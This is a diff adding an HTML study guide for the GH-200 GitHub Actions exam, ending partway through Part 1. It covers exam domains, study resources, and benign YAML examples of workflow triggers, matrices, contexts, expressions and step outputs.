@@ -1,0 +1,1675 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>GH-200 GitHub Actions – Study Guide &amp; Quick Notes</title>
+<style>
+  :root { --blue:#0969da; --line:#d1d9e0; --soft:#f6f8fa; --code:#eff1f3; }
+  * { box-sizing: border-box; }
+  body { font-family: "Segoe UI", Arial, sans-serif; margin: 0; color: #1f2328; line-height: 1.55; background: var(--soft); }
+  header { background: #24292f; color: #fff; padding: 1.2rem 1.5rem; }
+  header h1 { margin: 0; font-size: 1.5rem; }
+  header p { margin: .3rem 0 0; color: #c9d1d9; font-size: .92rem; }
+  header a { color: #79c0ff; }
+  .tools { display: flex; gap: .8rem; flex-wrap: wrap; align-items: center; margin-top: .8rem; }
+  .tools input[type=search] { padding: .4rem .6rem; border-radius: 6px; border: 1px solid #57606a; min-width: 260px; font-size: .92rem; }
+  .tools label { font-size: .88rem; color: #c9d1d9; cursor: pointer; }
+  .wrap { display: grid; grid-template-columns: 250px 1fr; gap: 1.2rem; max-width: 1300px; margin: 0 auto; padding: 1rem; }
+  nav { position: sticky; top: .8rem; align-self: start; background: #fff; border: 1px solid var(--line); border-radius: 8px; padding: .6rem .8rem; font-size: .86rem; max-height: calc(100vh - 1.6rem); overflow: auto; }
+  nav a { display: block; color: var(--blue); text-decoration: none; padding: .12rem 0; }
+  nav a.sub { padding-left: .9rem; font-size: .82rem; color: #3b4a5a; }
+  nav .grp { font-weight: 700; color: #59636e; font-size: .75rem; text-transform: uppercase; letter-spacing: .04em; margin: .6rem 0 .15rem; }
+  nav .count { color: #59636e; font-size: .8rem; }
+  main { min-width: 0; }
+  section { background: #fff; border: 1px solid var(--line); border-radius: 10px; padding: .4rem 1.4rem 1rem; margin-bottom: 1.2rem; }
+  h2 { color: var(--blue); border-bottom: 2px solid var(--blue); padding-bottom: .3rem; font-size: 1.25rem; }
+  h3 { font-size: 1.05rem; margin: 1rem 0 .4rem; color: #1f2328; }
+  h4 { font-size: .95rem; margin: .8rem 0 .3rem; }
+  .item { margin: .3rem 0 .9rem; }
+  .note { border: 1px solid var(--line); border-radius: 8px; padding: .6rem .9rem; margin: .6rem 0; }
+  .note .fact { font-weight: 600; }
+  .note .fact::before { content: "\25B8  "; color: var(--blue); }
+  .note .why { color: #424a53; font-size: .92rem; margin-top: .35rem; }
+  .hide-why .why, .hide-why .answers { display: none; }
+  code { background: var(--code); padding: 1px 4px; border-radius: 4px; font-size: .88em; font-family: Consolas, "Cascadia Code", monospace; }
+  pre { background: #1f2328; color: #e6edf3; padding: .7rem .9rem; border-radius: 6px; overflow: auto; font-size: .84em; line-height: 1.45; }
+  pre code { background: none; padding: 0; color: inherit; }
+  table { border-collapse: collapse; width: 100%; font-size: .9rem; margin: .5rem 0; }
+  th, td { border: 1px solid var(--line); padding: .35rem .55rem; text-align: left; vertical-align: top; }
+  th { background: #f0f3f6; }
+  ul { padding-left: 1.3rem; }
+  li { margin: .2rem 0; }
+  .trap { border-left: 4px solid #cf222e; background: #ffebe9; padding: .45rem .8rem; border-radius: 0 6px 6px 0; margin: .4rem 0 0; font-size: .92rem; }
+  .trap::before { content: "TRAP  "; font-weight: 700; color: #cf222e; font-size: .78rem; }
+  .ctx { border-left: 4px solid #9a6700; background: #fff8c5; padding: .45rem .8rem; border-radius: 0 6px 6px 0; margin: .4rem 0 0; font-size: .92rem; }
+  .ctx::before { content: "SCENARIO ANSWER  "; font-weight: 700; color: #9a6700; font-size: .74rem; }
+  .tip { border-left: 4px solid var(--blue); background: #ddf4ff; padding: .45rem .8rem; border-radius: 0 6px 6px 0; margin: .5rem 0; font-size: .92rem; }
+  .q { margin: .7rem 0; }
+  .q .opts { color: #424a53; font-size: .92rem; margin-left: 1rem; }
+  details.answers { border: 1px solid var(--line); border-radius: 8px; padding: .5rem .9rem; margin: .8rem 0; background: #f6fff8; }
+  details.answers summary { cursor: pointer; font-weight: 600; color: #1a7f37; }
+  details.answers ol { margin: .5rem 0; }
+  .gone { display: none !important; }
+  .qsub { border-top: 1px solid var(--line); margin-top: 1rem; }
+  .qsub:first-of-type { border-top: none; }
+  h3.qh { color: #0550ae; }
+  footer { color: #59636e; font-size: .85rem; text-align: center; padding: 0 1rem 1.5rem; }
+  @media (max-width: 860px) { .wrap { grid-template-columns: 1fr; } nav { position: static; max-height: none; } }
+
+  .c { color: #8b949e; }
+  .new { border-left: 4px solid #8250df; background: #fbefff; padding: .45rem .8rem; border-radius: 0 6px 6px 0; margin: .5rem 0; }
+  .new::before { content: "FROM MS LEARN  "; font-weight: 700; color: #8250df; font-size: .72rem; }
+  details.lq { border: 1px solid var(--line); border-radius: 6px; margin: .4rem 0; background: #fff; }
+  details.lq summary { cursor: pointer; padding: .45rem .7rem; font-weight: 500; }
+  details.lq div { padding: .2rem .9rem .6rem; border-top: 1px solid var(--line); background: #f6fff8; }
+  .lab { background: #fff8c5; border: 1px solid #d4a72c; border-radius: 6px; padding: .5rem .9rem; margin: .6rem 0; }
+  .lab b:first-child { color: #9a6700; }
+  .muted { color: #59636e; font-size: .88rem; }
+</style>
+</head>
+<body>
+<header>
+  <h1>GH-200 – GitHub Actions · Study Guide &amp; Quick Notes</h1>
+  <p>Expanded study guide, with examples and practice questions, plus my own quick notes from practising.
+     Based on the official Microsoft Learn study guide (skills measured as of January 2026; page updated 30 Nov 2026)
+     and the GitHub Actions documentation. Passing score: 700. Compiled 2026-12-09.
+     GitHub changes limits and defaults often, so check any number here against docs.github.com before the exam.<br>
+     Exam page: <a href="https://learn.microsoft.com/en-us/credentials/certifications/github-actions/">learn.microsoft.com – GitHub Actions certification</a></p>
+  <div class="tools">
+    <input type="search" id="q" placeholder="Filter (e.g. secret, matrix, fork)…">
+    <label><input type="checkbox" id="hideWhy"> Self-test mode (hide quick-note explanations and practice answers)</label>
+  </div>
+</header>
+
+<div class="wrap">
+<nav id="toc">
+  <a href="#domains">Exam domains</a>
+  <div class="grp">Study guide</div>
+  <a href="#plan">Study plan and resources</a>
+  <a href="#p1">1 · Author and manage workflows</a>
+  <a href="#p2">2 · Consume and troubleshoot workflows</a>
+  <a href="#p3">3 · Author and maintain actions</a>
+  <a href="#p4">4 · Manage Actions for the enterprise</a>
+  <a href="#p5">5 · Secure and optimize automation</a>
+  <a href="#p6">6 · Quick-reference tables</a>
+  <div class="grp">My quick notes</div>
+  <a href="#quick">My quick notes</a>
+  <a class="sub" href="#secrets">Secrets &amp; tokens</a>
+  <a class="sub" href="#triggers">Triggers &amp; events</a>
+  <a class="sub" href="#reuse">workflow_call vs workflow_run vs workflow_dispatch</a>
+  <a class="sub" href="#commands">Workflow commands, outputs &amp; results</a>
+  <a class="sub" href="#matrix">Matrix</a>
+  <a class="sub" href="#actions">Authoring actions</a>
+  <a class="sub" href="#runners">Runners</a>
+  <a class="sub" href="#cache">Caching</a>
+  <a class="sub" href="#protect">Branch protection, environments &amp; governance</a>
+  <a class="sub" href="#supply">Supply chain &amp; security</a>
+  <a href="#p8">8 · Extra topics from MS Learn</a>
+  <a class="sub" href="#p8-script">GitHub Script</a>
+  <a class="sub" href="#p8-ghes">GHES + github.com actions</a>
+  <a class="sub" href="#p8-audit">Audit, metrics, billing</a>
+  <a class="sub" href="#p8-deploy">Deploy and publish</a>
+  <div class="grp">Practice</div>
+  <a href="#resources">Resources</a>
+  <p class="count" id="count"></p>
+</nav>
+
+<main>
+
+<!-- ================================================================ -->
+<section id="domains">
+  <h2>Exam domains</h2>
+  <div class="item">
+  <table>
+    <tr><th>#</th><th>Domain</th><th>Weight</th><th>Section</th></tr>
+    <tr><td>1</td><td>Author and manage workflows</td><td>20–25%</td><td><a href="#p1">Part 1</a></td></tr>
+    <tr><td>2</td><td>Consume and troubleshoot workflows</td><td>15–20%</td><td><a href="#p2">Part 2</a></td></tr>
+    <tr><td>3</td><td>Author and maintain actions</td><td>15–20%</td><td><a href="#p3">Part 3</a></td></tr>
+    <tr><td>4</td><td>Manage GitHub Actions for the enterprise</td><td>20–25%</td><td><a href="#p4">Part 4</a></td></tr>
+    <tr><td>5</td><td>Secure and optimize automation</td><td>10–15%</td><td><a href="#p5">Part 5</a></td></tr>
+  </table>
+  <div class="tip"><b>How to use this guide.</b> Read one part, then build what it describes in a test repository. Most exam questions
+  show a YAML snippet and ask what happens or what to change. You learn to read YAML that way by writing and
+  running it, not by memorising lists.</div>
+  </div>
+</section>
+
+<!-- ================================================================ -->
+<section id="plan">
+  <h2>Study plan and resources</h2>
+
+
+<p><b>Exam:</b> about 60–65 questions (unofficial estimate; Microsoft publishes no count), around 100 minutes, pass mark 700/1000. Most questions show YAML and ask what happens or what to change. In multi-select questions, each correct option usually covers one requirement of the scenario.</p>
+<table>
+<tr><th>Use</th><th>Resource</th><th>Why</th></tr>
+<tr><td>Learn</td><td>This file, then <a href="GH-200%20All%20Topics%20%E2%80%93%20Docs%20How-tos.html">All Topics – Docs How-tos</a>, <a href="GH-200%20Visual%20Summary%20%E2%80%93%20Diagrams.html">Visual Summary – Diagrams</a> and <a href="GH-200%20Mind%20Map.html">Mind Map</a></td><td>This file follows the official skill list one bullet at a time</td></tr>
+<tr><td>Official course</td><td><a href="https://learn.microsoft.com/en-us/training/paths/github-actions/">MS Learn path: Automate your workflow with GitHub Actions</a> (4 modules: automate tasks, CI, deploy to Azure, GitHub Script) + <a href="https://learn.microsoft.com/en-us/training/modules/manage-github-actions-enterprise/">Manage GitHub Actions for the enterprise</a></td><td>Free; the enterprise module is the one practice tests cover least</td></tr>
+<tr><td>Reference</td><td><a href="https://docs.github.com/en/actions">docs.github.com/en/actions</a>: workflow syntax, contexts, events, security hardening, metadata syntax</td><td>Questions use the docs' exact wording and numbers</td></tr>
+<tr><td>Hands-on</td><td><a href="https://skills.github.com">GitHub Skills</a>: Hello GitHub Actions, Test with Actions, Reusable Workflows, Write JavaScript Actions, Publish Packages</td><td>Free, in your own repo</td></tr>
+<tr><td>Recall</td><td><a href="Quizes/index.html">Quizes/</a> (Practice Tests 1–7, 9 and 10), <a href="Dumps/">Dumps/</a> (Docs Dump Test, ExamTopics Topics 1–4), <a href="More/GH-200%20Traps%20by%20Question.html">More/Traps by Question</a>, <a href="More/GH-200%20Quiz%20Requirements%20%E2%80%93%20Distinct.html">More/Quiz Requirements – Distinct</a>, <a href="Shortens/index.html">Shortens/</a></td><td>Section 13 of <a href="Shortens/final-summary.html#myths">Shortens/final-summary</a> lists where the quiz answers are wrong</td></tr>
+<tr><td>Final check</td><td>Free Practice Assessment on the <a href="https://learn.microsoft.com/en-us/credentials/certifications/github-actions/">exam page</a>, and the <a href="https://aka.ms/examdemo">exam sandbox</a></td><td>Aim for 80%+ before you book</td></tr>
+</table>
+<div class="lab"><b>Lab repo (build this once).</b> One public test repo with: a CI workflow (matrix + cache + artifact + job summary), a <code>workflow_dispatch</code> deploy with an <code>environment</code> that needs your approval, one reusable workflow and its caller, one composite action and one JS action in <code>.github/actions/</code>, and one <code>actions/github-script</code> step that comments on a PR. Most "what happens if" questions are then things you have seen happen.</div>
+
+</section>
+
+<section id="p1">
+  <h2>Part 1 — Author and manage workflows (20–25%)</h2>
+
+  <div class="item">
+  <h3>1.1 Anatomy of a workflow</h3>
+  <p>A workflow is a YAML file in <code>.github/workflows/</code>. It contains one or more jobs. Each job runs on its own runner,
+  and jobs run in parallel unless <code>needs:</code> orders them. Each job contains steps, which run in order on the same runner
+  and share its file system.</p>
+<pre><code>name: CI                                 # shown in the Actions tab
+run-name: CI for ${{ github.ref_name }}  # name of each run (optional)
+on:
+  push:
+    branches: [main]
+  pull_request:
+permissions:                             # least privilege for GITHUB_TOKEN
+  contents: read
+env:                                     # workflow-level env
+  NODE_ENV: test
+defaults:
+  run:
+    shell: bash
+    working-directory: ./app
+concurrency:
+  group: ci-${{ github.ref }}
+  cancel-in-progress: true
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+          cache: npm
+      - run: npm ci
+      - run: npm test</code></pre>
+  <h4>Key job and step settings</h4>
+  <table>
+    <tr><th>Key</th><th>Level</th><th>What it does</th></tr>
+    <tr><td><code>runs-on</code></td><td>job</td><td>Runner label(s), for example <code>ubuntu-latest</code> or <code>[self-hosted, linux, x64]</code>, or a runner group</td></tr>
+    <tr><td><code>needs</code></td><td>job</td><td>Jobs that must finish successfully first; also gives access to their outputs</td></tr>
+    <tr><td><code>if</code></td><td>job, step</td><td>Condition. The <code>${{ }}</code> around it is optional</td></tr>
+    <tr><td><code>timeout-minutes</code></td><td>job, step</td><td>Default 360 minutes per job on GitHub-hosted runners</td></tr>
+    <tr><td><code>continue-on-error</code></td><td>job, step</td><td>A failure does not fail the job or run</td></tr>
+    <tr><td><code>environment</code></td><td>job</td><td>Deployment environment (protection rules, environment secrets); can have a <code>url</code></td></tr>
+    <tr><td><code>concurrency</code></td><td>workflow, job</td><td>At most one running and one pending run per group. <code>cancel-in-progress</code> defaults to false: the new run waits for the running one. With <code>true</code>, the running one is cancelled ("The operation was canceled.")</td></tr>
+    <tr><td><code>container</code></td><td>job</td><td>Runs every step of the job inside this container (Linux runners)</td></tr>
+    <tr><td><code>services</code></td><td>job</td><td>Sidecar containers such as a database, for tests</td></tr>
+    <tr><td><code>defaults.run</code></td><td>workflow, job</td><td>Default <code>shell</code> and <code>working-directory</code> for <code>run</code> steps</td></tr>
+    <tr><td><code>id</code></td><td>step</td><td>Needed to read the step's outputs as <code>steps.&lt;id&gt;.outputs.x</code></td></tr>
+    <tr><td><code>with</code> / <code>env</code></td><td>step</td><td>Inputs to an action / environment variables for the step</td></tr>
+  </table>
+  </div>
+
+  <div class="item">
+  <h3>1.2 Triggers (<code>on:</code>)</h3>
+  <table>
+    <tr><th>Event</th><th>Use</th><th>Things to know</th></tr>
+    <tr><td><code>push</code></td><td>Commits and tags pushed</td><td>Filters: <code>branches</code>, <code>branches-ignore</code>, <code>tags</code>, <code>paths</code>, <code>paths-ignore</code>. You can't use a filter and its <code>-ignore</code> form together for the same item; use <code>!pattern</code> instead</td></tr>
+    <tr><td><code>pull_request</code></td><td>PR activity</td><td>Default types: <code>opened</code>, <code>synchronize</code>, <code>reopened</code>. Runs on the merge commit. From a fork: read-only token, no secrets</td></tr>
+    <tr><td><code>pull_request_target</code></td><td>PRs, in the base repo's context</td><td>Has secrets and a write token. Never check out and run the PR's code with it</td></tr>
+    <tr><td><code>schedule</code></td><td>Cron (UTC)</td><td>Runs on the latest commit of the default branch. Shortest interval 5 minutes. Can be delayed at busy times. Disabled in public repos after 60 days without repo activity</td></tr>
+    <tr><td><code>workflow_dispatch</code></td><td>Manual run (UI, <code>gh</code>, REST)</td><td>Input types: <code>string</code>, <code>boolean</code>, <code>choice</code>, <code>number</code>, <code>environment</code>. The file must be on the default branch to appear in the UI</td></tr>
+    <tr><td><code>repository_dispatch</code></td><td>External webhook</td><td>Started by a REST call with an <code>event_type</code> and a <code>client_payload</code>; runs on the default branch</td></tr>
+    <tr><td><code>workflow_call</code></td><td>Makes the workflow reusable</td><td>Defines <code>inputs</code>, <code>secrets</code> and <code>outputs</code></td></tr>
+    <tr><td><code>workflow_run</code></td><td>After another workflow</td><td>Types <code>requested</code>, <code>in_progress</code>, <code>completed</code>. Has secrets even when the first run came from a fork. Chains at most 3 levels deep</td></tr>
+    <tr><td>Others</td><td><code>issues</code>, <code>issue_comment</code>, <code>release</code>, <code>create</code>, <code>delete</code>, <code>deployment</code>, <code>merge_group</code>, …</td><td>Most have <code>types:</code> to narrow the activity</td></tr>
+  </table>
+<pre><code>on:
+  push:
+    branches: [main, 'release/**']
+    paths: ['src/**', '!src/docs/**']
+  schedule:
+    - cron: '30 2 * * 1-5'   # 02:30 UTC, Monday to Friday
+  workflow_dispatch:
+    inputs:
+      environment:
+        type: environment
+        required: true
+      log-level:
+        type: choice
+        options: [info, debug]
+        default: info
+      dry-run:
+        type: boolean
+        default: true</code></pre>
+  <p>An event with no <code>types:</code> runs on every activity type of that event. <code>on: issues</code> alone runs when an issue is
+  opened, edited, closed, labelled, and so on.</p>
+  <p>To run only when a release is published (not for drafts, edits or <code>created</code>): <code>on: release: types: [published]</code>.</p>
+  <div class="trap">If both <code>branches</code> and <code>paths</code> are set on <code>push</code>, the workflow runs only when both filters match. Tags are
+  not affected by <code>branches</code>. A push that only creates tags does not match a <code>branches</code>-only filter.</div>
+  <div class="trap">Events caused by <code>GITHUB_TOKEN</code> (a push or a PR it creates, for example) do not start new workflow runs.
+  The exceptions are <code>workflow_dispatch</code> and <code>repository_dispatch</code>. To chain workflows, use a GitHub App token or a PAT.</div>
+  </div>
+
+  <div class="item">
+  <h3>1.3 Job dependencies and conditions</h3>
+<pre><code>jobs:
+  build: { runs-on: ubuntu-latest, steps: [ { run: make } ] }
+  test:
+    needs: build
+    runs-on: ubuntu-latest
+    steps: [ { run: make test } ]
+  deploy:
+    needs: [build, test]
+    if: github.ref == 'refs/heads/main' &amp;&amp; github.event_name == 'push'
+    runs-on: ubuntu-latest
+    steps: [ { run: ./deploy.sh } ]
+  notify:
+    needs: deploy
+    if: ${{ always() }}          # runs even if deploy failed or was skipped
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "deploy result = ${{ needs.deploy.result }}"</code></pre>
+  <table>
+    <tr><th>Status function</th><th>True when</th></tr>
+    <tr><td><code>success()</code></td><td>All earlier steps or needed jobs succeeded. This is the default when <code>if</code> has no status function</td></tr>
+    <tr><td><code>failure()</code></td><td>An earlier step, or any ancestor job, failed</td></tr>
+    <tr><td><code>always()</code></td><td>Always, even when the run is cancelled</td></tr>
+    <tr><td><code>cancelled()</code></td><td>The run was cancelled</td></tr>
+  </table>
+  <div class="trap">If a job in <code>needs</code> fails or is skipped, every job that depends on it is skipped, unless its <code>if</code> uses a status
+  function. Prefer <code>if: ${{ !cancelled() }}</code> to <code>always()</code>, so a cancelled run still stops. <code>needs.&lt;job&gt;.result</code> is
+  <code>success</code>, <code>failure</code>, <code>cancelled</code> or <code>skipped</code>.</div>
+  </div>
+
+  <div class="item">
+  <h3>1.4 Matrix strategy</h3>
+<pre><code>jobs:
+  test:
+    runs-on: ${{ matrix.os }}
+    strategy:
+      fail-fast: false        # default true: one failure cancels the other matrix jobs
+      max-parallel: 3
+      matrix:
+        os: [ubuntu-latest, windows-latest]
+        node: [18, 20, 22]
+        exclude:
+          - os: windows-latest
+            node: 18
+        include:
+          - os: ubuntu-latest   # adds a key to existing combinations
+            node: 22
+            coverage: true
+          - os: macos-latest    # no match, so a NEW combination is added
+            node: 22
+    steps:
+      - run: echo "${{ matrix.os }} / node ${{ matrix.node }}"</code></pre>
+  <ul>
+    <li>Combinations = product of the axes, then <code>exclude</code> is applied, then <code>include</code>. Above: 2 × 3 = 6, minus 1 excluded = 5, plus 1 new macOS job = <b>6 jobs</b>.</li>
+    <li>An <code>include</code> entry that matches existing combinations without overwriting any of their original values only adds keys to them. One that matches none is added as a new job.</li>
+    <li>A matrix can generate at most <b>256</b> jobs per workflow run.</li>
+    <li>Job names include the axis values, for example <code>test (ubuntu-latest, 20)</code>. You can re-run just one of them.</li>
+    <li><code>strategy.job-index</code> and <code>strategy.job-total</code> are useful for splitting tests.</li>
+  </ul>
+  <p>Dynamic matrix: build JSON in one job and read it with <code>fromJSON</code>:</p>
+<pre><code>jobs:
+  plan:
+    runs-on: ubuntu-latest
+    outputs:
+      targets: ${{ steps.t.outputs.targets }}
+    steps:
+      - id: t
+        run: echo 'targets=["api","web","worker"]' &gt;&gt; "$GITHUB_OUTPUT"
+  build:
+    needs: plan
+    strategy:
+      matrix:
+        target: ${{ fromJSON(needs.plan.outputs.targets) }}
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "building ${{ matrix.target }}"</code></pre>
+  <div class="trap">A matrix job's outputs are not merged. If several matrix jobs set the same output, the value that wins is not
+  defined. To gather results from every variant, use artifacts with unique names.</div>
+  </div>
+
+  <div class="item">
+  <h3>1.5 Runner images (as of the study guide)</h3>
+  <ul>
+    <li><code>ubuntu-latest</code> is Ubuntu 24.04. Ubuntu 20.04 has been retired, so a workflow pinned to <code>ubuntu-20.04</code> no longer gets a runner.</li>
+    <li><code>windows-latest</code> is moving to Windows Server 2025. Tools preinstalled on 2022 may be missing or at another version.</li>
+    <li>Pin a specific image (<code>ubuntu-24.04</code>) when you need a stable toolset, and <code>-latest</code> when you want to move with GitHub.</li>
+    <li>The "Set up job" step of every log shows the image name and version. The <code>actions/runner-images</code> repo lists the preinstalled software.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>1.6 Service containers and container jobs</h3>
+<pre><code>jobs:
+  test:
+    runs-on: ubuntu-latest
+    services:
+      postgres:
+        image: postgres:16
+        env:
+          POSTGRES_PASSWORD: postgres
+        ports: ['5432:5432']
+        options: &gt;-
+          --health-cmd "pg_isready -U postgres"
+          --health-interval 10s --health-timeout 5s --health-retries 5
+    steps:
+      - run: psql -h localhost -U postgres -c 'select 1'
+        env: { PGPASSWORD: postgres }</code></pre>
+  <ul>
+    <li>Job on the runner (above): reach the service at <code>localhost:&lt;mapped port&gt;</code>, so <code>ports</code> is needed.</li>
+    <li>Job in a container (<code>container: node:20</code>): reach the service by its label, for example <code>postgres:5432</code>, on a shared Docker network. No port mapping is needed.</li>
+    <li>Service and container jobs need a Linux runner. On a self-hosted runner, Docker must be installed.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>1.7 YAML anchors and aliases</h3>
+<pre><code>jobs:
+  test:
+    runs-on: ubuntu-latest
+    env: &amp;common-env            # anchor
+      NODE_ENV: test
+      LOG_LEVEL: info
+    steps:
+      - &amp;checkout               # anchor a whole step
+        uses: actions/checkout@v4
+      - run: npm test
+  lint:
+    runs-on: ubuntu-latest
+    env:
+      &lt;&lt;: *common-env           # merge key: copy the mapping…
+      LOG_LEVEL: debug          # …and override one value
+    steps:
+      - *checkout               # alias: reuse the step
+      - run: npm run lint</code></pre>
+  <p>Anchors work only inside one file. To read the YAML, replace each alias with the anchored content. With <code>&lt;&lt;</code>, keys
+  written next to it win over the merged ones.</p>
+  </div>
+
+  <div class="item">
+  <h3>1.8 Contexts</h3>
+  <table>
+    <tr><th>Context</th><th>Holds</th><th>Examples</th></tr>
+    <tr><td><code>github</code></td><td>The run and its event</td><td><code>github.event_name</code>, <code>github.ref</code> (<code>refs/heads/main</code>), <code>github.ref_name</code> (<code>main</code>), <code>github.sha</code>, <code>github.actor</code>, <code>github.repository</code>, <code>github.run_id</code>, <code>github.run_number</code>, <code>github.run_attempt</code>, <code>github.event.pull_request.number</code>, <code>github.head_ref</code> / <code>github.base_ref</code> (PRs only)</td></tr>
+    <tr><td><code>env</code></td><td>Variables set with <code>env:</code></td><td><code>env.NODE_ENV</code></td></tr>
+    <tr><td><code>vars</code></td><td>Configuration variables (org, repo, environment)</td><td><code>vars.API_URL</code></td></tr>
+    <tr><td><code>secrets</code></td><td>Secrets, plus <code>GITHUB_TOKEN</code></td><td><code>secrets.NPM_TOKEN</code></td></tr>
+    <tr><td><code>inputs</code></td><td><code>workflow_dispatch</code> / <code>workflow_call</code> inputs</td><td><code>inputs.dry-run</code></td></tr>
+    <tr><td><code>matrix</code> / <code>strategy</code></td><td>Current matrix values / strategy settings</td><td><code>matrix.os</code>, <code>strategy.fail-fast</code></td></tr>
+    <tr><td><code>needs</code></td><td>Outputs and results of needed jobs</td><td><code>needs.build.outputs.version</code>, <code>needs.build.result</code></td></tr>
+    <tr><td><code>steps</code></td><td>Earlier steps in this job (with an <code>id</code>)</td><td><code>steps.test.outputs.x</code>, <code>steps.test.outcome</code>, <code>steps.test.conclusion</code></td></tr>
+    <tr><td><code>job</code></td><td>Current job</td><td><code>job.status</code>, <code>job.services.postgres.ports['5432']</code></td></tr>
+    <tr><td><code>runner</code></td><td>The machine</td><td><code>runner.os</code>, <code>runner.arch</code>, <code>runner.temp</code>, <code>runner.tool_cache</code></td></tr>
+  </table>
+  <div class="trap"><code>steps.x.outcome</code> is the result before <code>continue-on-error</code> is applied. <code>steps.x.conclusion</code> is the result
+  after. A failing step with <code>continue-on-error: true</code> has <code>outcome == 'failure'</code> and <code>conclusion == 'success'</code>.</div>
+  <div class="trap">You can't use <code>secrets</code> directly in an <code>if:</code>. Map the secret to an env variable first, then test
+  <code>env.MY_SECRET != ''</code>. Not every context is available in every key: <code>matrix</code> is only available inside the job, and
+  <code>runs-on</code> can read <code>matrix</code>, <code>needs</code>, <code>inputs</code>, <code>vars</code> and <code>github</code>. Check the "context availability" table in the docs.</div>
+  </div>
+
+  <div class="item">
+  <h3>1.9 Expressions and functions</h3>
+  <ul>
+    <li><code>${{ }}</code> is replaced with a value before the step reaches the shell. <code>$VAR</code> (bash) or <code>$env:VAR</code> (PowerShell) is read by the shell at runtime.</li>
+    <li>Operators: <code>== != &lt; &gt; &amp;&amp; || !</code>. String comparison ignores case. Literal strings use single quotes: <code>'main'</code>.</li>
+    <li>Something like a ternary: <code>${{ github.ref == 'refs/heads/main' &amp;&amp; 'prod' || 'dev' }}</code>. It fails if the middle value is falsy (such as <code>''</code>).</li>
+  </ul>
+  <table>
+    <tr><th>Function</th><th>Example</th></tr>
+    <tr><td><code>contains(search, item)</code></td><td><code>contains(github.event.pull_request.labels.*.name, 'deploy')</code>, using the <code>*</code> filter to get an array</td></tr>
+    <tr><td><code>startsWith</code> / <code>endsWith</code></td><td><code>startsWith(github.ref, 'refs/tags/v')</code></td></tr>
+    <tr><td><code>format</code></td><td><code>format('{0}-{1}', runner.os, matrix.node)</code></td></tr>
+    <tr><td><code>join</code></td><td><code>join(matrix.targets, ', ')</code></td></tr>
+    <tr><td><code>toJSON</code> / <code>fromJSON</code></td><td>Print a context for debugging: <code>toJSON(github)</code>. Turn a string into an object, number or boolean: <code>fromJSON(inputs.count)</code></td></tr>
+    <tr><td><code>hashFiles</code></td><td><code>hashFiles('**/package-lock.json')</code>, a SHA-256 over matching files, used in cache keys. Empty string when no file matches</td></tr>
+  </table>
+  </div>
+
+  <div class="item">
+  <h3>1.10 Default environment variables</h3>
+  <table>
+    <tr><th>Variable</th><th>Value</th></tr>
+    <tr><td><code>CI</code></td><td>Always <code>true</code></td></tr>
+    <tr><td><code>GITHUB_SHA</code>, <code>GITHUB_REF</code>, <code>GITHUB_REF_NAME</code></td><td>Commit, full ref, short ref name</td></tr>
+    <tr><td><code>GITHUB_REPOSITORY</code>, <code>GITHUB_ACTOR</code>, <code>GITHUB_EVENT_NAME</code></td><td><code>owner/repo</code>, who triggered it, the event</td></tr>
+    <tr><td><code>GITHUB_WORKSPACE</code></td><td>Where <code>actions/checkout</code> puts the code</td></tr>
+    <tr><td><code>GITHUB_EVENT_PATH</code></td><td>Path to the full webhook payload as JSON</td></tr>
+    <tr><td><code>GITHUB_RUN_ID</code>, <code>GITHUB_RUN_NUMBER</code>, <code>GITHUB_RUN_ATTEMPT</code></td><td>Run identity and re-run count</td></tr>
+    <tr><td><code>RUNNER_OS</code>, <code>RUNNER_ARCH</code>, <code>RUNNER_TEMP</code>, <code>RUNNER_TOOL_CACHE</code></td><td>Runner details. <code>RUNNER_TEMP</code> is emptied at the start and end of every job</td></tr>
+    <tr><td><code>GITHUB_ENV</code>, <code>GITHUB_OUTPUT</code>, <code>GITHUB_PATH</code>, <code>GITHUB_STEP_SUMMARY</code>, <code>GITHUB_STATE</code></td><td>Paths of the environment files (next section)</td></tr>
+  </table>
+  <p>Default variables can't be overwritten with <code>env:</code>. Variables starting with <code>GITHUB_</code> or <code>RUNNER_</code> are reserved.</p>
+  </div>
+
+  <div class="item">
+  <h3>1.11 Passing data: environment files and workflow commands</h3>
+  <table>
+    <tr><th>File</th><th>Effect</th><th>Visible to</th></tr>
+    <tr><td><code>$GITHUB_ENV</code></td><td>Sets an environment variable</td><td>Later steps of the same job (not the current step)</td></tr>
+    <tr><td><code>$GITHUB_OUTPUT</code></td><td>Sets a step output</td><td><code>steps.&lt;id&gt;.outputs.&lt;name&gt;</code>, and other jobs through job outputs</td></tr>
+    <tr><td><code>$GITHUB_PATH</code></td><td>Adds a folder to <code>PATH</code></td><td>Later steps</td></tr>
+    <tr><td><code>$GITHUB_STEP_SUMMARY</code></td><td>Markdown shown on the run's summary page</td><td>People reading the run (up to 1 MiB per step)</td></tr>
+    <tr><td><code>$GITHUB_STATE</code></td><td>Saves state for an action's <code>pre</code> / <code>post</code> scripts</td><td>The same action</td></tr>
+  </table>
+<pre><code># bash
+echo "version=1.2.3" &gt;&gt; "$GITHUB_OUTPUT"
+echo "BUILD_DIR=dist" &gt;&gt; "$GITHUB_ENV"
+echo "$HOME/.local/bin" &gt;&gt; "$GITHUB_PATH"
+# multi-line value: name&lt;&lt;DELIMITER ... DELIMITER
+{
+  echo "notes&lt;&lt;EOF"
+  cat CHANGELOG.md
+  echo "EOF"
+} &gt;&gt; "$GITHUB_OUTPUT"
+
+# PowerShell
+"version=1.2.3" | Out-File -FilePath $env:GITHUB_OUTPUT -Append
+"BUILD_DIR=dist" | Out-File -FilePath $env:GITHUB_ENV -Append</code></pre>
+  <h4>Job outputs</h4>
+<pre><code>jobs:
+  build:
+    runs-on: ubuntu-latest
+    outputs:
+      version: ${{ steps.v.outputs.version }}   # map step output to job output
+    steps:
+      - id: v
+        run: echo "version=1.2.3" &gt;&gt; "$GITHUB_OUTPUT"
+  release:
+    needs: build
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "Releasing ${{ needs.build.outputs.version }}"</code></pre>
+  <div class="trap">An output that contains a secret is masked and not passed to the next job. Outputs are Unicode strings, at
+  most 1 MB per job and 50 MB per run in total.</div>
